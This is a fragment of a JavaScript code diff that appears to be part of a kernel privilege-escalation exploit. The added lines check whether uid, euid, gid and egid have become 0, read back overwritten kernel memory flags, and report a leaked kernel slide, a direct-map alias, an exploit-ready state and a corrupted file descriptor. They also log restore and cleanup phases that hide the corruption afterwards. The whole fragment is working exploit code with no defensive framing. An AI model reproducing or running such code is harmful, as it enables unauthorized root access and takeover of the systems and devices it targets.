+      const restoreOk = (rs === 0 && rw === P714_SZ && rs2 === 0 && rr === P714_SZ && rcw === 0x1c && rcr === 0x1c && rsub === 0 && rslp === 0);
+      q.dbgRootFinal = (q.rootOk && uidR === 0 && euidR === 0 && gidR === 0 && egidR === 0);
+      if (ph === 'verify') {
+        let post = [];
+        try {
+          const b = read_memory(q.drOut, 32, 'P714POST');
+          post.push(p714U64(b, 0), p714U64(b, 8), p714U64(b, 16), p714U64(b, 24));
+        } catch (e) { post = [0n, 0n, 0n, 0n]; }
+        q.flagsPost = post;
+        const match = (q.flagsNew.length === 4 && post[0] === q.flagsNew[0] && post[1] === q.flagsNew[1] && post[2] === q.flagsNew[2] && post[3] === q.flagsNew[3]);
+        const wrOk = (q.writeRet.length === 4 && q.writeRet.every((x) => x === 0));
+        q.verifyOk = match && wrOk;
+        const h64 = (x) => '0x' + BigInt.asUintN(64, x).toString(16).padStart(16, '0');
+        p714Sync('P714K', `alias=${h64(q.dmapAlias)}|postSf=${h64(post[0])}|postT=${h64(post[1])}|postQa=${h64(post[2])}|postUt=${h64(post[3])}|newSf=${h64(q.flagsNew[0])}|newT=${h64(q.flagsNew[1])}|newQa=${h64(q.flagsNew[2])}|newUt=${h64(q.flagsNew[3])}|readMatch=${match ? 1 : 0}|wrRet=${q.writeRet.join(',')}|restore=${rs},${rw},${rs2},${rr},${rcw},${rcr},${rsub},${rslp}|restoreOk=${restoreOk ? 1 : 0}|uidR=${uidR}|euidR=${euidR}|gidR=${gidR}|egidR=${egidR}|rootFinal=${q.dbgRootFinal ? 1 : 0}|verifyOk=${q.verifyOk ? 1 : 0}|err=${err}`);
+      } else {
+        p714Sync('P714R', `alias=${q.dmapAlias.toString(16)}|restore=${rs},${rw},${rs2},${rr},${rcw},${rcr},${rsub},${rslp}|restoreOk=${restoreOk ? 1 : 0}|uidR=${uidR}|euidR=${euidR}|gidR=${gidR}|egidR=${egidR}|rootFinal=${q.dbgRootFinal ? 1 : 0}|err=${err}`);
+      }
+      q.phase = 'cleanup';
+      return false;
+    }
+    if (ph === 'cleanup') {
+      if (q.cleanupN > 0) q.cleanupCur = q.cleanupStartUsed + q.cleanupN;
+      const err = p714ReadErrno(v, q);
+      if (R === P714_ROUNDS - 1) {
+        p714Sync('P714$', `leak=${q.leak}|slide=0x${q.slide.toString(16)}|ready=${q.exploitReady ? 1 : 0}|hit=${q.hitFd}|rootOk=${q.rootOk ? 1 : 0}|pid=${q.pid}|dmap=0x${q.dmapBase.toString(16)}|alias=0x${q.dmapAlias.toString(16)}|pageOk=${q.pageOk ? 1 : 0}|aliasOk=${q.aliasOk ? 1 : 0}|verifyOk=${q.verifyOk ? 1 : 0}|rootFinal=${q.dbgRootFinal ? 1 : 0}|cleanup=${q.cleanupCur}|rangeEnd=${q.cleanupEnd}|testOk=${q.testOk ? 1 : 0}|copyOk=${q.pageCopyOk ? 1 : 0}|phase=${q.phase}|err=${err}`);
+        return true;
+      }
+      return false;
+    }
+    return false;
+  }
+  return false;
+}
